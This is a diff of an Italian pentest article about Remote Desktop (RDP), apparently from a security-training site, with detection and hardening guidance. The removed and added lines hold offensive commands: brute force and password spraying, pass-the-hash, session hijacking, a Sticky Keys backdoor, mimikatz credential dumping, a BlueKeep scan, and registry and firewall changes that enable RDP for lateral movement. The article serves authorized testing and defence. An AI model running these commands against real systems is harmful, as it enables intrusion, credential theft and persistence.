+`cmdkey` mostra i nomi dei server e degli utenti, non le password. Ti dice però dove andare dopo.
 
-Le credenziali RDP salvate sono decriptabili con [Mimikatz DPAPI](/articoli/mimikatz/):
+### BlueKeep: controllare CVE-2019-0708
 
-```
-mimikatz # vault::cred
-```
+**BlueKeep** permette di eseguire codice senza password. Colpisce Windows XP, Vista, 7, Server 2003, 2008 e 2008 R2 non aggiornati. Windows 8, Server 2012 e le versioni dopo non ne soffrono. Questo modulo controlla soltanto:
 
-### File .rdp
-
-```powershell
-# Cerca file .rdp con credenziali salvate
-dir C:\Users\*\Documents\*.rdp /s
-dir C:\Users\*\Desktop\*.rdp /s
+```bash
+msfconsole -q
+use auxiliary/scanner/rdp/cve_2019_0708_bluekeep
+set RHOSTS 192.168.56.20
+run
 ```
 
-I file `.rdp` possono contenere username e, raramente, password criptate.
+Fermati al controllo. L'exploit può bloccare il server con una schermata blu: provalo solo se il cliente lo ha chiesto per iscritto.
 
-## 9. Detection & Hardening
+### Raggiungere RDP dentro una rete
 
-### Blue Team
+Spesso la 3389 è chiusa da fuori e aperta all'interno. Se hai un accesso SSH a una macchina in mezzo, crea un tunnel:
 
-| Indicatore         | Event ID         | Descrizione                    |
-| ------------------ | ---------------- | ------------------------------ |
-| Login RDP riuscito | **4624** Type 10 | RemoteInteractive logon        |
-| Login RDP fallito  | **4625** Type 10 | Brute force indicator          |
-| Session hijacking  | **4778**         | Session reconnected            |
-| NLA failure        | **6273**         | CredSSP authentication failure |
+```bash
+ssh -L 13389:10.10.20.5:3389 alice@192.168.56.10
+xfreerdp /v:127.0.0.1:13389 /u:bob
+```
 
-### Hardening
+Da lì parte il [movimento laterale](/articoli/lateral-movement/): si passa da un computer all'altro con credenziali valide. Se hai un terminale da amministratore ma RDP è spento, questi comandi lo accendono:
 
-* **NLA obbligatorio** — `Require Network Level Authentication` nelle Group Policy
-* **Non esporre RDP su Internet** — usa VPN o jump host
-* **Account lockout policy** — 5 tentativi, lockout 30 minuti
-* **MFA per RDP** — Duo, Azure MFA, o altre soluzioni
-* **LAPS** — password administrator locali uniche per ogni macchina
-* **Restricted Admin Mode** disabilitato (impedisce PtH via RDP)
-* **Firewall** — porta 3389 raggiungibile solo da IP autorizzati
-* **Patch** — BlueKeep e DejaBlue sono del 2019, ma sistemi non patchati esistono ancora
-* **Remote Desktop Gateway** — centralizza l'accesso RDP con TLS e audit
+```bash
+reg add "HKLM\SYSTEM\CurrentControlSet\Control\Terminal Server" /v fDenyTSConnections /t REG_DWORD /d 0 /f
+netsh advfirewall firewall set rule group="@FirewallAPI.dll,-28752" new enable=Yes
+```
 
-## 10. Cheat Sheet Finale
+È una modifica ben visibile. Se ti basta un terminale, [WinRM](/articoli/porta-5985-winrm/) fa meno rumore.
 
-| Azione              | Comando                                                              |
-| ------------------- | -------------------------------------------------------------------- |
-| Nmap                | `nmap -sV -p 3389 --script=rdp-ntlm-info,rdp-enum-encryption target` |
-| BlueKeep scan       | `msfconsole → use auxiliary/scanner/rdp/cve_2019_0708_bluekeep`      |
-| Brute force         | `crowbar -b rdp -s target/32 -u admin -C wordlist -n 1`              |
-| Password spray      | `crackmapexec rdp subnet -u users.txt -p 'Corp2026!'`                |
-| Connect (password)  | `xfreerdp /v:target /u:user /p:pass /d:DOMAIN /cert:ignore`          |
-| Connect (PtH)       | `xfreerdp /v:target /u:admin /pth:HASH /cert:ignore`                 |
-| Share locale        | `xfreerdp ... /drive:share,/tmp/tools`                               |
-| Session hijack      | `tscon SESSION_ID /dest:console` (come SYSTEM)                       |
-| Enable RDP          | `reg add "HKLM\...\Terminal Server" /v fDenyTSConnections /d 0`      |
-| Sticky Keys         | `copy cmd.exe sethc.exe`                                             |
-| Credenziali salvate | `cmdkey /list` o `mimikatz # vault::cred`                            |
+### Sticky Keys: la porta di servizio nella schermata di accesso
 
-***
+Premendo Maiusc cinque volte Windows apre `sethc.exe`. Chi è già amministratore può far partire al suo posto il prompt dei comandi, con i permessi di SYSTEM e prima del login. È un modo noto per **rientrare in seguito**. Controlla se qualcuno lo ha fatto:
 
-Riferimento: Microsoft RDP documentation, BlueKeep CVE-2019-0708, MITRE ATT\&CK T1021.001, HackTricks RDP. Uso esclusivo in ambienti autorizzati.
+```bash
+reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe"
+```
 
-> [hackita.it/supporto](/supporto) — [hackita.it/servizi](/servizi).
+Se compare un valore `Debugger`, qualcuno ha deviato quel programma. Controlla anche che `sethc.exe` sia ancora il file firmato da Microsoft.
+
+## Riconoscere un attacco RDP nei log
+
+| Evento | Che cosa significa | Quando preoccuparsi |
+| --- | --- | --- |
+| **4624** tipo 10 | Accesso con Desktop remoto riuscito | Orario o indirizzo insoliti |
+| **4625** | Accesso fallito | Tanti errori in pochi minuti. Con NLA può comparire il tipo 3 |
+| **4778** | Sessione ripresa | Riconnessione senza un nuovo accesso |
+| **4779** | Sessione scollegata | Utile per ricostruire i tempi |
+
+```bash
+# Accessi RDP riusciti: ora, utente, indirizzo di chi entra
+Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4624} -MaxEvents 2000 |
+  Where-Object { $_.Properties[8].Value -eq 10 } |
+  Select-Object TimeCreated, @{n='User';e={$_.Properties[5].Value}}, @{n='IP';e={$_.Properties[18].Value}}
+# Accessi falliti contati per indirizzo
+Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4625} -MaxEvents 2000 |
+  Group-Object { $_.Properties[19].Value } | Sort-Object Count -Descending
+```
+
+Il segnale più chiaro è la sequenza: molti **4625** dallo stesso indirizzo e poi un **4624** riuscito. Il registro di Terminal Services conserva anche collegamenti e disconnessioni:
+
+```bash
+Get-WinEvent -LogName 'Microsoft-Windows-TerminalServices-LocalSessionManager/Operational' -MaxEvents 20 |
+  Select-Object TimeCreated, Id, Message
+```
+
+## Come difendersi: mettere in sicurezza RDP
+
+- **Mai la 3389 su Internet.** Passa da una VPN o da un gateway di Desktop remoto.
+- **Secondo fattore** (MFA) per ogni accesso da fuori.
+- **NLA obbligatorio**, così il desktop si apre solo dopo il login.
+- **Pochi utenti** nel gruppo Remote Desktop Users. Controllalo ogni mese.
+- **Blocco degli account** dopo alcuni errori, e password diverse per ogni amministratore locale.
+- **Sessioni scollegate chiuse** in automatico dopo un tempo breve: fermano il furto di sessione.
+- **Firewall**: la porta risponde solo agli indirizzi di chi amministra.
+- **Aggiornamenti** installati, e RDP spento dove non serve.
+
+Chi amministra server dovrebbe collegarsi con **Remote Credential Guard**: `mstsc /remoteGuard`. Le credenziali restano sul tuo PC, quindi un server compromesso non può rubarle. Funziona con Kerberos, cioè dentro un dominio.
+
+## Domande frequenti
+
+**RDP è sicuro?** Sì, dentro una rete protetta e aggiornata, con NLA e secondo fattore. Esposto su Internet con una sola password è uno dei bersagli preferiti.
+
+**RDP è come una VPN?** No. RDP ti fa usare un singolo computer, una VPN ti collega a una rete. Spesso si usano insieme.
+
+**RDP usa TCP o UDP?** Entrambi, sulla porta 3389. TCP è indispensabile, UDP migliora la fluidità.
+
+**Chi è davanti al PC vede quello che faccio?** Di norma no: sui Windows per uso personale lo schermo locale si blocca mentre sei collegato.
+
+**Esiste un RDP gratis?** Desktop remoto è compreso in Windows Pro. Diffida dei siti che regalano «free RDP»: sono server di altri, e chi li gestisce può vedere password e file.
+
+## Fonti
+
+- [Microsoft: usare Desktop remoto](https://support.microsoft.com/en-us/windows/how-to-use-remote-desktop-5fe128d5-8fb1-7a23-3b8a-41e636865e8c)
+- [Microsoft: cambiare la porta di Desktop remoto](https://learn.microsoft.com/en-us/windows-server/remote/remote-desktop-services/clients/change-listening-port)
+- [Microsoft: risolvere i problemi di Desktop remoto](https://learn.microsoft.com/en-us/troubleshoot/windows-server/remote/rdp-error-general-troubleshooting)
